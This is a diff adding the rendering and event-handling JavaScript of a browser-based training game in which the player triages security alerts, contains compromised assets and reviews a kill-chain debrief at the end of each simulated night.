+ const tag = a.status==='open' ? `<span class="age ${late?'late':''}">${age}m</span>` : `<span class="vd ${a.verdict}">${a.verdict==='mal'?'Malicious':'Benign'}</span>`;
+ return `<button class="acard sev-${a.def.sev} ${a.status}" data-alert="${a.id}"><div class="bar"></div><div class="cb"><div class="ct">${esc(a.def.title)}</div><div class="cm"><span class="sv">${a.def.sev}</span> · ${esc(a.def.src)} · ${clock(a.arrived)}</div></div>${tag}${!a.seen&&a.status==='open'?'<span class="new"></span>':''}</button>`;
+}
+function renderLogRes(){
+ const r = $('#logres'); if (!r) return;
+ const q = S.search.trim().toLowerCase();
+ let list = S.events.filter(e=>e.t<=S.now);
+ if (q) list = list.filter(e=>(e.src+' '+e.text).toLowerCase().includes(q));
+ list.sort((a,b)=>b.t-a.t||b.seq-a.seq);
+ r.innerHTML = `<div class="cnt">${list.length} event${list.length===1?'':'s'}${q?' matching':''} · newest first</div>` + list.slice(0,400).map(evHTML).join('');
+}
+function evHTML(e){ return `<div class="ev ${e.src==='SOAR'?'soar':''}"><div class="eh"><span class="et">${clock(e.t,true)}</span><span class="es">${esc(e.src)}</span></div><div class="ex">${hl(e.text)}</div></div>`; }
+function respHTML(){
+ const cont = [...S.contained.keys()]; const groups = {};
+ Object.values(ENTS).forEach(e=>{ (groups[e.kind] = groups[e.kind] || []).push(e); });
+ return `<div class="card intel"><h4>Tonight\u2019s intel</h4><ul>${SC.intel.map(i=>`<li>${esc(i)}</li>`).join('')}</ul></div>
+  <h5 class="sec">Active containment · ${cont.length}</h5>${cont.length ? cont.map(entRow).join('') : '<p class="mu pad small">Nothing contained yet. Open any entity to act on it.</p>'}
+  <h5 class="sec">Asset & identity directory</h5>${Object.keys(groups).map(k=>`<div class="grp">${KIND[k].pl}</div>`+groups[k].map(e=>entRow(e.id)).join('')).join('')}`;
+}
+function entRow(id){ const e = ENTS[id], off = S.contained.has(id);
+ return `<button class="erow k-${e.kind}" data-ent="${id}"><span class="dot ${off?'off':''}"></span><span class="el" style="color:var(--tx)">${esc(e.label)}<small>${esc(e.info)}</small></span><span class="st ${off?'off':''}">${off?KIND[e.kind].off:KIND[e.kind].on}</span></button>`; }
+
+function openSheet(item){ S.stack.push(item); S.ver++; renderSheet(true); }
+function renderSheet(fresh){
+ const sh = $('#sheet'); if (!sh) return;
+ if (!S.stack.length){ sh.className='sheet hidden'; sh.innerHTML=''; sh.dataset.key=''; return; }
+ const top = S.stack[S.stack.length-1], key = top.type+':'+top.id;
+ const body = sh.querySelector('.sbody'); const st = (!fresh && body && sh.dataset.key===key) ? body.scrollTop : 0;
+ sh.className = 'sheet'+(fresh?' fresh':''); sh.dataset.key = key;
+ const label = top.type==='alert' ? 'Alert' : KIND[ENTS[top.id].kind].name;
+ sh.innerHTML = `<div class="shade" data-act="close"></div><div class="panel"><div class="shead">${S.stack.length>1?'<button data-act="back">‹ Back</button>':'<span style="min-width:60px"></span>'}<span class="sk">${label}</span><button data-act="close" aria-label="Close">✕</button></div><div class="sbody">${top.type==='alert'?alertBody(top.id):entBody(top.id)}</div></div>`;
+ sh.querySelector('.sbody').scrollTop = st;
+}
+function alertBody(id){
+ const a = S.alerts.find(x=>x.id===id); if (!a) return '';
+ if (!a.seen){ a.seen = true; }
+ const d = a.def, ev = a.ev.filter(e=>e.t<=S.now), ents = [...new Set(ev.flatMap(e=>e.ents))];
+ let h = `<span class="sevtag sev-${d.sev}">${d.sev}</span><h2>${esc(d.title)}</h2>
+  <div class="meta">${esc(d.src)} · fired ${clock(a.arrived)} · ${a.status==='open'?`open ${Math.floor(S.now-a.arrived)}m`:'closed '+clock(a.closedAt)}</div>
+  <p class="desc">${esc(d.desc)}</p><h4>Evidence</h4>${ev.map(evHTML).join('')}
+  <h4>Entities <small>tap to pivot and contain</small></h4><div class="chips">${ents.map(chip).join('')}</div>`;
+ if (a.hinted) h += `<div class="hint"><b>Senior analyst:</b> ${esc(d.hint)}</div>`;
+ else if (!S.over) h += `<button class="ghost" data-act="hint" data-id="${id}">Ask the senior analyst for a hint<small>−50</small></button>`;
+ if (S.over){ h += `<div class="hint" style="border-color:var(--bd);background:var(--p2)"><b style="color:${a.truth==='tp'?'var(--rd)':'var(--ac)'}">${a.truth==='tp'?'Real attack':'False positive'}.</b> ${esc(d.explain)}</div>`; }
+ else if (a.status==='open') h += `<div class="verdict"><button class="mal" data-act="verdict" data-id="${id}" data-v="mal">Malicious</button><button class="ben" data-act="verdict" data-id="${id}" data-v="benign">Benign</button></div><p class="mu small">Closing records your call. To contain, open the entities above.</p>`;
+ else h += `<div class="closed ${a.verdict}">Closed as <b>${a.verdict==='mal'?'Malicious':'Benign'}</b> at ${clock(a.closedAt)}<button data-act="reopen" data-id="${id}">Reopen</button></div>`;
+ return h;
+}
+function chip(id){ const e = ENTS[id], off = S.contained.has(id); return `<button class="chip k-${e.kind} ${off?'off':''}" data-ent="${id}">${esc(e.label)}<small>${off?KIND[e.kind].off:KIND[e.kind].name}</small></button>`; }
+function entBody(id){
+ const e = ENTS[id], k = KIND[e.kind], off = S.contained.has(id);
+ const evs = S.events.filter(x=>x.t<=S.now && x.ents.includes(id)).sort((a,b)=>b.t-a.t||b.seq-a.seq);
+ const al = S.alerts.filter(a=>a.ev.some(x=>x.t<=S.now && x.ents.includes(id)));
+ const armed = S.armed && S.armed.id===id && Date.now()-S.armed.at < 3000;
+ return `<div class="kind k-${e.kind}">${k.name}</div><h2 class="mono">${esc(e.label)}</h2><p class="desc">${esc(e.info)}</p>
+  <div class="status ${off?'off':''}">Status: <b>${off?k.off:k.on}</b></div>
+  ${S.over?'':`<button class="act ${off?'undo':''} ${armed?'armed':''}" data-act="contain" data-id="${id}">${armed?'Tap again to confirm':(off?k.undo:k.act)}</button>`}
+  ${al.length?`<h4>Related alerts</h4>`+al.map(cardHTML).join(''):''}
+  <h4>Related events <small>${evs.length}</small></h4>${evs.map(evHTML).join('') || '<p class="mu small">Nothing yet.</p>'}`;
+}
+
+function chainHTML(ch){
+ return `<div class="chain"><div class="chn">${esc(ch.def.name)}</div>${ch.def.steps.map((st,i)=>{
+  const f = ch.fired.find(x=>x.id===st.id); let cls, lab;
+  if (f){ cls='hit'; lab='Happened at '+clock(f.t); }
+  else if (ch.stoppedAt===st.id){ cls='blk'; lab='Blocked here'; }
+  else if (ch.skipped.includes(st.id)){ cls='blk'; lab='Blocked, but the attacker moved on'; }
+  else if (!ch.stopped && i===ch.ptr && !S.breach){ cls='pend'; lab = ch.fired.length ? 'Still possible at handoff' : 'Not reached before handoff'; }
+  else { cls='nev'; lab='Never happened'; }
+  return `<div class="stp ${cls}"><span class="sd"></span><div><b>${esc(st.stage)}</b><small>${lab}</small></div></div>`; }).join('')}</div>`;
+}
+function renderDebrief(){
+ stopLoop(); dialog('');
+ const r = S.result;
+ const next = SCN.find(s=>s.num===SC.num+1);
+ const fh = [...S.footholds];
+ const contRows = fh.map(id=>`<div class="cr"><span class="m ${S.contained.has(id)?'ok':'bad'}">${S.contained.has(id)?'✓':'✗'}</span><span class="l k-${ENTS[id].kind}">${esc(ENTS[id].label)}</span><span class="n">${S.contained.has(id)?'Compromised, contained':'Compromised, still live'}</span></div>`).join('')
+  + r.coll.map(id=>`<div class="cr"><span class="m bad">!</span><span class="l k-${ENTS[id].kind}">${esc(ENTS[id].label)}</span><span class="n">Innocent, contained: −${ENTS[id].cost}</span></div>`).join('');
+ const reviews = [...S.alerts].sort((a,b)=>a.arrived-b.arrived).map(a=>`<div class="rv ${a.result}"><div class="rh"><span class="ri">${a.result==='ok'?'✓':a.result==='wrong'?'✗':a.result==='fatal'?'☠':'–'}</span><b>${esc(a.def.title)}</b><span class="rp">${a.result==='fatal'?'':(a.pts>0?'+':'')+a.pts}</span></div>
+  <div class="rm"><span class="${a.truth==='tp'?'tp-tag':'fp-tag'}">${a.truth==='tp'?'Real attack':'False positive'}</span> · ${clock(a.arrived)} · your call: ${a.status!=='closed'?'left open':(a.verdict==='mal'?'Malicious':'Benign')}${a.hinted?' · hint used':''}</div><p>${esc(a.def.explain)}</p></div>`).join('');
+ app.innerHTML = `<div class="scr deb">
+  <div class="nn">NIGHT ${SC.num} · ${esc(SC.name).toUpperCase()} · DEBRIEF</div>
+  <div class="gradebox"><div class="grade g-${r.grade}">${r.grade}</div><div><div class="outcome ${r.oc}">${esc(r.headline)}</div><p>${esc(r.summary)}</p><div class="score">${r.total} pts<small>${r.pct}% of par</small></div></div></div>
+  <h4>Score</h4><div class="lines">${r.lines.map(l=>`<div class="ln"><span>${esc(l.label)}</span><b class="${l.pts<0?'neg':'pos'}">${l.pts>0?'+':''}${l.pts}</b></div>`).join('')}</div>
+  <h4>Kill chain</h4>${S.chains.map(chainHTML).join('')}
+  <h4>Containment</h4>${contRows?`<div class="crw">${contRows}</div>`:'<p class="mu small">The attacker never got a foothold, and you contained nothing innocent.</p>'}
+  <h4>Alert review</h4>${reviews || '<p class="mu small">No alerts fired.</p>'}
+  <div class="based"><b>Based on:</b> ${esc(SC.based)}</div>
+  <div class="row">
+   ${next?`<button class="primary" data-act="brief" data-id="${next.id}">Night ${next.num}: ${esc(next.name)} →</button>`:`<div class="card" style="text-align:center"><b>All four nights cleared.</b><p class="mu small" style="margin-top:6px">Replay any night for a higher grade. S needs fast, clean containment with no collateral damage.</p></div>`}
+   <button class="primary alt" data-act="start" data-id="${SC.id}">Replay night ${SC.num}</button>
+   <button class="ghost" data-act="menu">All nights</button></div></div>`;
+}
+
+function toast(msg,sev){ const t = $('#toast'); if (!t) return; t.textContent = msg; t.className = 'show'+(sev?' sev-'+sev:''); clearTimeout(TT); TT = setTimeout(()=>{ t.className=''; },2800); }
+function dialog(html){ const d = $('#dlg'); if (!d) return; d.innerHTML = html ? `<div class="dlg"><div class="box">${html}</div></div>` : ''; }
+function refreshAll(){ S.ver++; refresh(true); }
+const getA = id => S.alerts.find(a=>a.id===id);
+
+const ACT = {
+ menu:()=>renderMenu(),
+ brief:el=>renderBrief(el.dataset.id),
+ start:el=>startGame(el.dataset.id),
+ speed:el=>{ if (S.over) return; S.speed = +el.dataset.s; renderSpeed(); },
+ tab:el=>{ S.tab = el.dataset.t; renderTabs(); renderView(); $('#view').scrollTop = 0; },
+ close:()=>{ S.stack = []; renderSheet(); renderView(); },
+ back:()=>{ S.stack.pop(); renderSheet(true); },
+ verdict:el=>{ const a = getA(el.dataset.id); a.status='closed'; a.verdict=el.dataset.v; a.closedAt=S.now; if (a.firstClosedAt==null) a.firstClosedAt=S.now; toast('Closed as '+(a.verdict==='mal'?'Malicious':'Benign')); refreshAll(); },
+ reopen:el=>{ const a = getA(el.dataset.id); a.status='open'; refreshAll(); },
+ hint:el=>{ const a = getA(el.dataset.id); if (!a.hinted){ a.hinted = true; S.hints++; } refreshAll(); },
+ contain:el=>{ const id = el.dataset.id;
+  if (!(S.armed && S.armed.id===id && Date.now()-S.armed.at < 3000)){ S.armed = {id,at:Date.now()}; renderSheet(); setTimeout(()=>{ if (S && S.armed && S.armed.id===id){ S.armed = null; renderSheet(); } },3050); return; }
+  S.armed = null; toggleContain(id); },
+ handoff:()=>dialog(`<h3>Hand off to the day shift?</h3><p>The shift ends now and you\u2019re scored on what you\u2019ve done. If the attacker still has a way in, the day shift finds out the hard way.</p><button class="primary" data-act="endnow">Hand off now</button><button class="ghost" data-act="dlgx">Keep working</button>`),
+ dlgx:()=>dialog(''),
+ endnow:()=>{ dialog(''); endShift('handoff'); },
+ debrief:()=>{ dialog(''); renderDebrief(); }
+};
+
+document.addEventListener('click', ev => {
+ const el = ev.target.closest('[data-act],[data-ent],[data-alert]'); if (!el) return;
+ if (el.dataset.act !== undefined){ const f = ACT[el.dataset.act]; if (f) f(el); return; }
+ if (!S) return;
+ if (el.dataset.ent){ openSheet({type:'ent',id:el.dataset.ent}); return; }
+ if (el.dataset.alert){ openSheet({type:'alert',id:el.dataset.alert}); }
+});
+document.addEventListener('visibilitychange', () => { if (document.hidden && S && !S.over && S.speed){ S.speed = 0; renderSpeed(); } });
+
+renderMenu();
+</script>
+</body>
+</html>
